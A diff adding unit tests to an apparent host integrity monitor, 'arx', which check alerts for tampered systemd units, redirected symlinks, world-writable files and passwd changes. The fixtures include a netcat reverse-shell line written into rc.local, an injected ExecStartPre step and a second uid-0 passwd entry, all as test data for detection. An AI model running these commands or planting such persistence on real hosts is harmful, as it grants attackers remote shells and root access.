@@ -20,6 +20,7 @@ from unittest import mock  # noqa: E402
 
 sys.path.insert(0, os.path.join(os.path.dirname(__file__), "..", "src"))
 
+from arx import config  # noqa: E402
 from arx.modules import baseline, integrity, service  # noqa: E402
 
 SNAP = {"sets": {"executables": [], "listen_ports": [], "services": [], "login_users": []}, "gauges": {}}
@@ -89,6 +90,66 @@ class LearningSeesEveryWatchedFile(unittest.TestCase):
         self.write("etc/systemd/system/arx-learn.timer", tmr + "ExecStartPre=/tmp/x\n")
         self.fold()
         self.assertEqual(self.b["integrity_alerts"][-1]["paths"], [timer])
+
+    def installed(self, text="[Service]\nExecStart=/usr/bin/arx guard\n"):
+        """Arx's unit, sealed, and the link that enables it, both after the first sample."""
+        unit = self.write("etc/systemd/system/arx.service", text)
+        wants = os.path.join(self.d, "etc/systemd/system/multi-user.target.wants")
+        os.makedirs(wants, exist_ok=True)
+        link = os.path.join(wants, "arx.service")
+        if not os.path.lexists(link):
+            os.symlink(unit, link)
+        self.layout["systemd"] = [unit, link]
+        p = mock.patch.object(integrity, "_SYSTEMD_DIRS", (os.path.join(self.d, "etc/systemd/system"),))
+        p.start()
+        self.addCleanup(p.stop)
+        config.write_json(config.state_dir() / "self.json", {unit: service._sha(unit)})
+        return unit, link
+
+    def test_the_units_of_arx_installed_after_the_first_sample_are_not_reported(self):
+        unit, _link = self.installed()
+        old = {"passwd": [os.path.join(self.d, "etc/passwd")], "systemd_units": [unit]}
+        with mock.patch.object(baseline, "integrity_paths", lambda: old), \
+                mock.patch.object(integrity, "legacy_groups", lambda: old):
+            self.fold()
+            baseline.fold(self.b, SNAP, watched=baseline._watched_now(fresh=False))
+        self.assertEqual(self.b.get("integrity_alerts"), [])
+
+    def test_a_unit_of_arx_with_other_content_is_reported(self):
+        unit, _link = self.installed()
+        self.write("etc/systemd/system/arx.service", "[Service]\nExecStart=/opt/other\n")
+        self.fold()
+        self.assertEqual(self.b["integrity_alerts"][-1]["paths"], [unit])
+
+    def test_a_link_that_leads_elsewhere_is_reported(self):
+        link = os.path.join(self.d, "etc/a.service")
+        os.symlink("/usr/lib/systemd/system/a.service", link)
+        self.layout["systemd"] = [link]
+        self.b = baseline.fold(baseline.new_baseline(), SNAP)
+        self.fold()
+        self.assertEqual(self.b.get("integrity_alerts"), [])
+        os.unlink(link)
+        os.symlink("/srv/a.service", link)
+        self.fold()
+        self.assertEqual(self.b["integrity_alerts"][-1]["paths"], [link])
+
+    def test_a_file_that_anyone_can_now_write_is_reported(self):
+        os.chmod(self.rc, 0o666)
+        self.fold()
+        self.assertEqual(self.b["integrity_alerts"][-1]["paths"], [self.rc])
+
+    def test_a_unit_named_like_arx_that_arx_did_not_seal_is_reported(self):
+        unit, link = self.installed()
+        other = self.write("etc/systemd/system/arx-other.service", "[Service]\nExecStart=/opt/other\n")
+        self.layout["systemd"] = [unit, link, other]
+        self.fold()
+        self.assertEqual(self.b["integrity_alerts"][-1]["paths"], [other])
+
+    def test_a_group_that_is_not_read_file_by_file_still_counts_as_a_whole(self):
+        self.write("etc/passwd", "root:x:0:0:root:/root:/bin/bash\nx:x:0:0::/:/bin/sh\n")
+        with mock.patch.object(integrity, "legacy_groups", lambda: {"passwd": [os.path.join(self.d, "etc/passwd")]}):
+            self.fold()
+        self.assertEqual(self.b["integrity_alerts"][-1]["changed"], ["passwd"])
 
     def test_status_shows_the_paths(self):
         self.write("etc/rc.local", "#!/bin/sh\nnc -e /bin/sh 1.2.3.4 9\n")
